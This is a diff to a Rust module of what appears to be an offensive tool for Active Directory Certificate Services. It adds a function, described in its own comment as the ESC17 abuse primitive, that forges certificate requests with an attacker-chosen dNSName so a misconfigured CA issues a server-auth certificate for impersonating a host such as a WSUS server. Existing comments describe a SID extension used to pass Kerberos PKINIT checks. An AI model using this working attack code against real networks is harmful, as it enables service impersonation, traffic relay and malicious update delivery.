@@ -22,22 +22,22 @@ fn der_len(n: usize) -> Vec<u8> {
     o.extend(b);
     o
 }
-fn tlv(tag: u8, content: &[u8]) -> Vec<u8> {
+pub(crate) fn tlv(tag: u8, content: &[u8]) -> Vec<u8> {
     let mut o = vec![tag];
     o.extend(der_len(content.len()));
     o.extend_from_slice(content);
     o
 }
-fn seq(c: &[u8]) -> Vec<u8> {
+pub(crate) fn seq(c: &[u8]) -> Vec<u8> {
     tlv(0x30, c)
 }
-fn set(c: &[u8]) -> Vec<u8> {
+pub(crate) fn set(c: &[u8]) -> Vec<u8> {
     tlv(0x31, c)
 }
-fn ctx(n: u8, c: &[u8]) -> Vec<u8> {
+pub(crate) fn ctx(n: u8, c: &[u8]) -> Vec<u8> {
     tlv(0xA0 | n, c) // constructed context-specific [n]
 }
-fn oid(parts: &[u32]) -> Vec<u8> {
+pub(crate) fn oid(parts: &[u32]) -> Vec<u8> {
     let mut b = vec![(parts[0] * 40 + parts[1]) as u8];
     for &p in &parts[2..] {
         let mut stack = vec![(p & 0x7f) as u8];
@@ -51,7 +51,7 @@ fn oid(parts: &[u32]) -> Vec<u8> {
     }
     tlv(0x06, &b)
 }
-fn int_bytes(mut b: Vec<u8>) -> Vec<u8> {
+pub(crate) fn int_bytes(mut b: Vec<u8>) -> Vec<u8> {
     if b.is_empty() {
         b.push(0);
     }
@@ -60,15 +60,15 @@ fn int_bytes(mut b: Vec<u8>) -> Vec<u8> {
     }
     tlv(0x02, &b)
 }
-fn bit_string(c: &[u8]) -> Vec<u8> {
+pub(crate) fn bit_string(c: &[u8]) -> Vec<u8> {
     let mut v = vec![0u8]; // 0 unused bits
     v.extend_from_slice(c);
     tlv(0x03, &v)
 }
-fn utf8(s: &str) -> Vec<u8> {
+pub(crate) fn utf8(s: &str) -> Vec<u8> {
     tlv(0x0c, s.as_bytes())
 }
-fn null() -> Vec<u8> {
+pub(crate) fn null() -> Vec<u8> {
     vec![0x05, 0x00]
 }
 
@@ -95,7 +95,7 @@ pub struct Csr {
 /// When this extension rides in the issued cert, Windows 2019+/KB5014754 KDCs read the SID as
 /// authoritative and PKINIT succeeds even under Full Enforcement (Feb 2025 default). Without it,
 /// modern KDCs return `KDC_ERR_CERTIFICATE_MISMATCH` (RFC 4556 §3.2.3 code 66).
-fn build_sid_ext_value(sid: &str) -> Vec<u8> {
+pub(crate) fn build_sid_ext_value(sid: &str) -> Vec<u8> {
     let inner_octet = tlv(0x04, sid.as_bytes()); // OCTET STRING <SID ascii>
     let value_explicit = ctx(0, &inner_octet); // [0] EXPLICIT
     let type_id = oid(&[1, 3, 6, 1, 4, 1, 311, 25, 2, 1]);
@@ -193,6 +193,57 @@ pub fn build_csr_from_key(
     Ok(Csr { der: csr, key_pem })
 }
 
+/// Build a PKCS#10 CSR carrying a **dNSName** SAN — the ESC17 abuse primitive.
+///
+/// On an enrollee-supplies-subject template whose EKU is Server Authentication (or Any-Purpose /
+/// none), the CA honors the requester-supplied SAN, so a CSR with `dNSName=wsus.corp.local`
+/// yields a server-auth cert that authenticates **as that TLS host**. The issued cert is then used
+/// to impersonate the service (e.g. relay WSUS update traffic), not to PKINIT — a server-auth EKU
+/// cannot drive a Kerberos AS-exchange, so there is no SID / UPN leg here.
+pub fn build_csr_dns_san(subject_cn: &str, dns_name: &str) -> Result<Csr> {
+    let mut rng = rand::thread_rng();
+    let key = RsaPrivateKey::new(&mut rng, 2048)?;
+    build_csr_dns_san_from_key(&key, subject_cn, dns_name)
+}
+
+/// [`build_csr_dns_san`] from a caller-supplied key (no key generation).
+pub fn build_csr_dns_san_from_key(
+    key: &RsaPrivateKey,
+    subject_cn: &str,
+    dns_name: &str,
+) -> Result<Csr> {
+    let pk = key.to_public_key();
+
+    let rsa_pub = seq(&[
+        int_bytes(pk.n().to_bytes_be()),
+        int_bytes(pk.e().to_bytes_be()),
+    ]
+    .concat());
+    let alg_rsa = seq(&[oid(&[1, 2, 840, 113549, 1, 1, 1]), null()].concat());
+    let spki = seq(&[alg_rsa, bit_string(&rsa_pub)].concat());
+
+    let rdn = set(&seq(&[oid(&[2, 5, 4, 3]), utf8(subject_cn)].concat()));
+    let name = seq(&rdn);
+
+    // SubjectAltName with a single dNSName GeneralName: [2] IMPLICIT IA5String → primitive
+    // context tag 0x82, content = the ASCII FQDN.
+    let dns_gn = tlv(0x82, dns_name.as_bytes());
+    let san = seq(&dns_gn); // SubjectAltName ::= SEQUENCE OF GeneralName
+    let san_ext = seq(&[oid(&[2, 5, 29, 17]), tlv(0x04, &san)].concat());
+    let exts = seq(&san_ext); // SEQUENCE OF Extension
+    let attr = seq(&[oid(&[1, 2, 840, 113549, 1, 9, 14]), set(&exts)].concat()); // extensionRequest
+    let attributes = ctx(0, &attr);
+
+    let cri = seq(&[int_bytes(vec![0]), name, spki, attributes].concat());
+
+    let sig = key.sign(Pkcs1v15Sign::new::<Sha256>(), &Sha256::digest(&cri))?;
+    let sig_alg = seq(&[oid(&[1, 2, 840, 113549, 1, 1, 11]), null()].concat());
+    let csr = seq(&[cri, sig_alg, bit_string(&sig)].concat());
+
+    let key_pem = key.to_pkcs8_pem(rsa::pkcs8::LineEnding::LF)?.to_string();
+    Ok(Csr { der: csr, key_pem })
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -277,6 +328,36 @@ mod tests {
             c.der.windows(sid_ext_oid.len()).any(|w| w == sid_ext_oid),
             "SID extension missing"
         );
+    }
+
+    #[test]
+    fn dns_san_csr_carries_dnsname_and_san_oid() {
+        let c = build_csr_dns_san("WSUS", "wsus.corp.local").unwrap();
+        assert_eq!(c.der[0], 0x30); // outer PKCS#10 SEQUENCE
+                                    // SAN extension OID (2.5.29.17) present.
+        let san_oid: &[u8] = &[0x06, 0x03, 0x55, 0x1d, 0x11];
+        assert!(
+            c.der.windows(san_oid.len()).any(|w| w == san_oid),
+            "SAN extension OID missing"
+        );
+        // dNSName GeneralName is a primitive [2] tag (0x82) immediately followed by the length and
+        // the ASCII FQDN — assert the tag+len+value run appears verbatim.
+        let dns = b"wsus.corp.local";
+        let mut want = vec![0x82u8, dns.len() as u8];
+        want.extend_from_slice(dns);
+        assert!(
+            c.der.windows(want.len()).any(|w| w == want),
+            "dNSName [2] IA5String SAN entry missing"
+        );
+        // Must NOT carry a UPN otherName OID (1.3.6.1.4.1.311.20.2.3) — this is a server-auth path.
+        let upn_oid: &[u8] = &[
+            0x06, 0x0a, 0x2b, 0x06, 0x01, 0x04, 0x01, 0x82, 0x37, 0x14, 0x02, 0x03,
+        ];
+        assert!(
+            !c.der.windows(upn_oid.len()).any(|w| w == upn_oid),
+            "dNSName CSR must not carry a UPN otherName"
+        );
+        assert!(c.key_pem.contains("BEGIN PRIVATE KEY"));
     }
 
     #[test]
